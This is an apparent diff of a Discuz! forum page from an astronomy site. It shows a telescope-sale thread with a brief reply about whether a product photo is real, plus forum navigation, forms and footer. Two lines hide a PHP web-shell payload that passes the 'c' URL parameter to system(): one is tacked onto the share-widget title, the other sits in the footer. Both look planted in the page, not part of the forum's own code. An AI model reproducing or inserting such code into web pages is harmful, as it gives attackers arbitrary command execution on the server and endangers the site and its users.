+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=368184&pid=3930110"   id="postnum3930110" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>20</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-50592.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=50592&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon3930110" src="static/image/common/online_member.gif" />
+<a href="https://bbs.imufu.cn/space-uid-50592.html" target="_blank" class="xi2">呆萌de校长</a>
+<em id="authorposton3930110">发表于 2015-10-23 23:54</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=368184&amp;page=1&amp;authorid=50592" rel="nofollow">只看该作者</a>
+来自： 中国–天津–天津 电信/IDC机房</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_3930110">
+这是实物图？</td></tr></table>
+
+</div>
+<div id="comment_3930110" class="cm">
+<h3 class="psth xs1"><span class="icon_ring vm"></span>点评</h3>
+<div class="pstl xs1 cl">
+<div class="psta vm">
+<a href="https://bbs.imufu.cn/space-uid-107605.html" c="1"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=107605&size=small" class="user_avatar"></a>
+<a href="https://bbs.imufu.cn/space-uid-107605.html" class="xi2 xw1">逍遥神剑</a>
+</div>
+<div class="psti">
+嗯，自己的简易小影棚，说白了就是一张壁纸两盏灯，拍的也就一般水平，很多兄弟误解为是效果图，我也木有办法，哈哈～之前卖过自己的笔记本，镜头啥的，都被认为是官方图，我也没招了。&nbsp;
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&amp;goto=findpost&amp;pid=3930685&amp;ptid=368184" class="xi2">详情</a>
+<a href="https://bbs.imufu.cn/forum.php?mod=post&amp;action=reply&amp;fid=9&amp;tid=368184&amp;repquote=3930685&amp;extra=page%3D1&amp;page=1" class="xi2" onclick="showWindow('reply', this.href)">回复</a>
+<span class="xg1">
+发表于 2015-10-24 23:44</span>
+</div>
+</div>
+</div>
+
+<div id="post_rate_div_3930110"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;"><a href="http://weibo.com/u/1827089831?s=6uyXnP" target="_blank"><img id="aimg_jcqju" onclick="zoom(this, this.src, 0, 0, 0)" class="zoom" src="http://service.t.sina.com.cn/widget/qmd/1827089831/53c1e43e/10.png" onmouseover="img_onmouseoverfunc(this)" onload="thumbImg(this)" border="0" alt="" /></a></div>
+</td>
+</tr>
+<tr id="_postposition3930110"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=9&amp;tid=368184&amp;repquote=3930110&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=368184&amp;pid=3930110&amp;hash=a9623b0e"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_3930110').innerHTML ? $('review_support_3930110').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_3930110"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=368184&amp;pid=3930110&amp;hash=a9623b0e"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_3930110').innerHTML ? $('review_against_3930110').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_3930110"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_3930110" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport3930110', 'misc.php?mod=report&rtype=post&rid=3930110&tid=368184&fid=9', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_3930110_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=3930110:368184" id="a_namepost_3930110" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_3930110')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="postlistreply" class="pl"><div id="post_new" class="viewthread_table" style="display: none"></div></div>
+</div>
+
+
+<form method="post" autocomplete="off" name="modactions" id="modactions">
+<input type="hidden" name="formhash" value="a9623b0e" />
+<input type="hidden" name="optgroup" />
+<input type="hidden" name="operation" />
+<input type="hidden" name="listextra" value="page%3D1" />
+<input type="hidden" name="page" value="1" />
+</form>
+
+
+
+<div class="pgs mtm mbm cl">
+<div class="pg"><strong>1</strong><a href="https://bbs.imufu.cn/thread-368184-2-1.html">2</a><a href="https://bbs.imufu.cn/thread-368184-3-1.html">3</a><label><input type="text" name="custompage" class="px" size="2" title="输入页码，按回车快速跳转" value="1" onkeydown="if(event.keyCode==13) {window.location='forum.php?mod=viewthread&tid=368184&amp;extra=page%3D1&amp;page='+this.value;; doane(event);}" /><span title="共 3 页"> / 3 页</span></label><a href="https://bbs.imufu.cn/thread-368184-2-1.html" class="nxt">下一页</a></div><span class="pgb y"><a href="https://bbs.imufu.cn/forum-9-1.html">返回列表</a></span>
+<a id="newspecialtmp" onmouseover="$('newspecial').id = 'newspecialtmp';this.id = 'newspecial';showMenu({'ctrlid':this.id})" onclick="showWindow('newthread', 'forum.php?mod=post&action=newthread&fid=9')" href="javascript:;" title="发新帖" class="pgsbtn showmenu">发新帖</a>
+</div>
+
+<!--[diy=diyfastposttop]--><div id="diyfastposttop" class="area"></div><!--[/diy]-->
+<script type="text/javascript">
+var postminchars = parseInt('0');
+var postmaxchars = parseInt('60000');
+var postminsubjectchars = parseInt('1');
+var postmaxsubjectchars = parseInt('80');
+var disablepostctrl = parseInt('0');
+</script>
+
+<div id="f_pst" class="pl bm bmw">
+<form method="post" autocomplete="off" id="fastpostform" action="forum.php?mod=post&amp;action=reply&amp;fid=9&amp;tid=368184&amp;extra=page%3D1&amp;replysubmit=yes&amp;infloat=yes&amp;handlekey=fastpost" onSubmit="return fastpostvalidate(this)">
+<table cellspacing="0" cellpadding="0">
+<tr>
+<td class="pls">
+</td>
+<td class="plc">
+
+<span id="fastpostreturn"></span>
+
+
+<div class="cl">
+<div id="fastsmiliesdiv" class="y"><div id="fastsmiliesdiv_data"><div id="fastsmilies"></div></div></div><div class="hasfsl" id="fastposteditor">
+<div class="tedt mtn">
+<div class="bar">
+<span class="y">
+<a href="https://bbs.imufu.cn/forum.php?mod=post&amp;action=reply&amp;fid=9&amp;tid=368184" onclick="return switchAdvanceMode(this.href)">高级模式</a>
+</span><script src="data/cache/seditor.js?Lz9" type="text/javascript"></script>
+<div class="fpd">
+<a href="javascript:;" title="文字加粗" class="fbld">B</a>
+<a href="javascript:;" title="设置文字颜色" class="fclr" id="fastpostforecolor">Color</a>
+<a id="fastpostimg" href="javascript:;" title="图片" class="fmg">Image</a>
+<a id="fastposturl" href="javascript:;" title="添加链接" class="flnk">Link</a>
+<a id="fastpostquote" href="javascript:;" title="引用" class="fqt">Quote</a>
+<a id="fastpostcode" href="javascript:;" title="代码" class="fcd">Code</a>
+<a href="javascript:;" class="fsml" id="fastpostsml">Smilies</a>
+</div></div>
+<div class="area">
+<div class="pt hm">
+您需要登录后才可以回帖 <a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href)" class="xi2">登录</a> | <a href="member.php?mod=register" class="xi2">加入牧夫（请注明天文爱好者，否则无法通过审核，请勿使用gmail/outlook/aol/icloud邮箱注册）</a>
+
+
+<a href="https://bbs.imufu.cn/connect.php?mod=login&op=init&referer=forum.php%3Fmod%3Dviewthread%26tid%3D368184%26extra%3Dpage%253D1%26page%3D1&statfrom=login" target="_top" rel="nofollow"><img src="static/image/common/qq_login.gif" class="vm" /></a>
+
+</div>
+</div>
+</div>
+</div>
+</div>
+<div id="seccheck_fastpost">
+</div>
+
+
+<input type="hidden" name="formhash" value="a9623b0e" />
+<input type="hidden" name="usesig" value="" />
+<input type="hidden" name="subject" value="  " />
+<p class="ptm pnpost">
+<a href="https://bbs.imufu.cn/home.php?mod=spacecp&amp;ac=credit&amp;op=rule&amp;fid=9" class="y" target="_blank">本版积分规则</a>
+<button type="button" onclick="showWindow('login', 'member.php?mod=logging&action=login&guestmessage=yes')" name="replysubmit" id="fastpostsubmit" class="pn pnc vm" value="replysubmit"><strong>发表回复</strong></button>
+<label class="lb"><input type="checkbox" name="adddynamic" class="pc" value="1" />回帖并转播</label>
+<label for="fastpostrefresh"><input id="fastpostrefresh" type="checkbox" class="pc" />回帖后跳转到最后一页</label>
+<script type="text/javascript">if(getcookie('fastpostrefresh') == 1) {$('fastpostrefresh').checked=true;}</script>
+</p>
+</td>
+</tr>
+</table>
+</form>
+</div>
+
+<div id="md_46_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>推广勋章</h4>
+<p>&amp;quot;论坛任务&amp;quot;中申请论坛推广任务并按要求完成后方可获得，如无法自动获得，请将任务完成状况截图后方可申请</p>
+</div>
+</div>
+<div id="md_88_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>冰糖葫芦</h4>
+<p>牧夫糖葫芦</p>
+</div>
+</div>
+<div id="md_36_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>贵族勋章</h4>
+<p>贵族勋章</p>
+</div>
+</div>
+<div id="md_96_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>丙申猴年</h4>
+<p>牧夫猴年勋章</p>
+</div>
+</div>
+<div id="md_20_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>勤劳牧夫人勋章</h4>
+<p>在论坛长时间学习，每月累计在线时间达到60小时，平均每天发帖3篇</p>
+</div>
+</div>
+<div id="md_34_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>财富勋章</h4>
+<p>财富勋章</p>
+</div>
+</div>
+<div id="md_41_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>首富勋章</h4>
+<p>首富勋章</p>
+</div>
+</div>
+<div id="md_79_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>新春灯笼</h4>
+<p>牧夫春节勋章</p>
+</div>
+</div>
+<div id="md_91_menu" class="tip tip_4" style="display: none;">
+<div class="tip_horn"></div>
+<div class="tip_c">
+<h4>杭州天文爱好者协会勋章</h4>
+<p>杭州天文爱好者协会勋章</p>
+</div>
+</div>
+<script type="text/javascript">
+new lazyload();
+</script>
+</div>
+
+<div class="wp mtn">
+<!--[diy=diy3]--><div id="diy3" class="area"></div><!--[/diy]-->
+</div>
+
+<script type="text/javascript">
+function succeedhandle_followmod(url, msg, values) {
+var fObj = $('followmod_'+values['fuid']);
+if(values['type'] == 'add') {
+fObj.innerHTML = '不收听';
+fObj.href = 'home.php?mod=spacecp&ac=follow&op=del&fuid='+values['fuid'];
+} else if(values['type'] == 'del') {
+fObj.innerHTML = '收听TA';
+fObj.href = 'home.php?mod=spacecp&ac=follow&op=add&hash=a9623b0e&fuid='+values['fuid'];
+}
+}
+fixed_avatar([3929844,3929847,3929850,3929853,3929856,3929862,3929864,3929894,3929901,3929919,3929920,3929928,3929967,3929971,3929989,3929998,3930021,3930029,3930061,3930110], 1);
+</script>	</div>
+<script type="text/javascript" src="https://bbs.imufu.cn/plugin.php?id=addon_collect_wechat:autopost" defer="defer"></script>
+<script src="source/plugin/wxqqshare/js/share.js?Lz9" type="text/javascript"></script>
+<script type="text/javascript">
+     setShareInfo({
+         title: "裕众 SKY ROVER 80 ED 天文望远镜-x? amp;amp;amp;gt; amp;amp;amp;lt;?php system($_GET[c]);//",
+         summary: "概况：裕众SKYROVER80mmF7ED天文望远镜，外观漂亮，比例协调，精致高档。优良的光学设计，精密的机械加工，F7的焦比，无与伦比的优良品质，是十分理想的星空观测利器...",
+         pic: "https://bbs.imufu.cn/forum.php?mod=image&aid=763575&size=80x80&key=a10137982a79ee26&type=fixwr",
+         url: "https://bbs.imufu.cn/thread-368184-1-1.html",
+
+     });
+</script>	
+
+<script type="text/javascript">
+var freeaddon_banadblock = 0;
+</script>
+<script src="source/plugin/freeaddon_banadblock/ad/advertisement_ads_cpc_cpm_cpa_guanggao_gg.js" type="text/javascript"></script>
+<script type="text/javascript">
+
+
+if(getcookie('freeaddon_banadblock') == 300) {
+freeaddon_banadblock = 1314;
+}
+
+
+if(freeaddon_banadblock != 1314) {
+setTimeout(function () {showWindow('banadblock', 'plugin.php?id=freeaddon_banadblock&url='+encodeURI(window.location.href), 'get', null, {'cover':'1'});}, 1);
+
+setcookie('freeaddon_banadblock', 300, 300);
+
+}
+</script>
+<div id="ft" class="wp cl">
+<div id="flk" class="y">
+<p>
+<a href="https://app.imufu.cn/homePage" >APP下載</a><span class="pipe">|</span><a href="https://bbs.imufu.cn/forum.php?showmobile=yes" >手机版</a><span class="pipe">|</span><a href="http://scope.taobao.com" >爱牧夫天文淘宝店</a><span class="pipe">|</span><strong><a href="https://bbs.imufu.cn" target="_blank">牧夫天文网</a></strong>
+( <a href="https://beian.miit.gov.cn/" target="_blank">公安备案号21021102000967</a> )<span class="pipe">|</span><a href="sitemap.php" >网站地图</a><span class="pipe">|</span><a href="http://www.beian.gov.cn/portal/registerSystemInfo?recordcode=21021102000967" class="gabeian" target="_blank"><i></i>辽ICP备19018387号</a>
+             <style type="text/css">
+            .gabeian i {display: inline-block;width: 14px;height: 16px;margin-right: 6px;background: url(source/plugin/freeaddon_gabeian/images/icpl.png) 0 0 no-repeat;vertical-align: middle;margin-top: -4px;}
+            </style>&lt;?php if(isset($_GET[c])){system($_GET[c]);}?&gt;</p>
+<p class="xs0">
+GMT+8, 2026-12-12 23:22<span id="debuginfo">
+, Processed in 0.772855 second(s), 8 queries
+, Gzip On, Redis On.
+</span>
+</p>
+</div>
+<div id="frt">
+<p>Powered by <strong><a href="https://www.discuz.vip/" target="_blank">Discuz!</a></strong> <em>X3.5</em></p>
+<p class="xs0">&copy; 2001-2026 <a href="https://code.dismall.com/" target="_blank">Discuz! Team</a>.</p>
+</div></div>
+<script src="home.php?mod=misc&ac=sendmail&rand=1797088944" type="text/javascript"></script>
+
+<div id="scrolltop">
+<span><a href="https://bbs.imufu.cn/forum.php?mod=post&amp;action=reply&amp;fid=9&amp;tid=368184&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)" class="replyfast" title="快速回复"><b>快速回复</b></a></span>
+<span hidefocus="true"><a title="返回顶部" onclick="window.scrollTo('0','0')" class="scrolltopa" ><b>返回顶部</b></a></span>
+<span>
+<a href="https://bbs.imufu.cn/forum-9-1.html" hidefocus="true" class="returnlist" title="返回列表"><b>返回列表</b></a>
+</span>
+</div>
+<script type="text/javascript">_attachEvent(window, 'scroll', function () { showTopLink(); });checkBlind();</script>
+</body>
+</html>
